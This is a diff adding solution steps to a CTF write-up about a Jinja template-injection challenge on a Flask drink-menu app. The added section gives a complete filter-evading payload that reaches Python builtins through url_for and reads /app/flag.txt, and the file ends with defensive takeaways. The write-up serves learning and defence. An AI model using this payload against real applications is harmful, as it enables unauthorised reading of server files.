@@ -27,5 +27,13 @@ heading = "Result"
 text = "The accepted solve demonstrated that the template context could disclose local content. The menu preview displayed the flag, and the N0v4CTF checker awarded 100 points."
 
 [[sections]]
+heading = "Solution steps"
+text = "1. Submit {{7*7}} as the drink name. The preview displays 49, confirming Jinja template injection. A direct file-reading payload using cycler is rejected with a keyword-blocked message.\n\n2. Use the Flask template context value url_for to reach its globals and builtins. The filter blocks literal words, so assemble sensitive names using attr, get, concatenation, and chr.\n\n3. The working expression is: {%set b=(url_for|attr('_'~'_glo'~'bals'~'_'~'_'))|attr('get')('_'~'_built'~'ins'~'_'~'_')%}{%set c=b|attr('get')('c'~'hr')%}{%set f=(b|attr('get')('o'~'pen'))(c(47)~'app'~c(47)~'f'~'lag.txt')%}{{f|attr('r'~'ead')()}}\n\n4. It reads /app/flag.txt. The preview returns NVR{SS1I_VERY_EASY_:))}; the checker confirmed Correct! +100 points. The source notes infer the mechanism from observed behavior because application source was not available."
+images = [
+  { src = "assets/writeups/n0v4ctf-2026/pycafe-evidence-ssti-probe.png", alt = "PyCafe preview evaluates the expression {{7*7}} as 49.", caption = "This simple expression confirms that the menu field is rendered as a template." },
+  { src = "assets/writeups/n0v4ctf-2026/pycafe-evidence-flag-preview.png", alt = "PyCafe menu preview displaying the challenge flag.", caption = "The extended payload reads the flag from the template context." },
+]
+
+[[sections]]
 heading = "Defensive takeaways"
 text = "Use a fixed template and pass the drink name as a string. Apply HTML escaping, limit the rendering process's permissions, and verify that template-like text is displayed literally during regression checks."
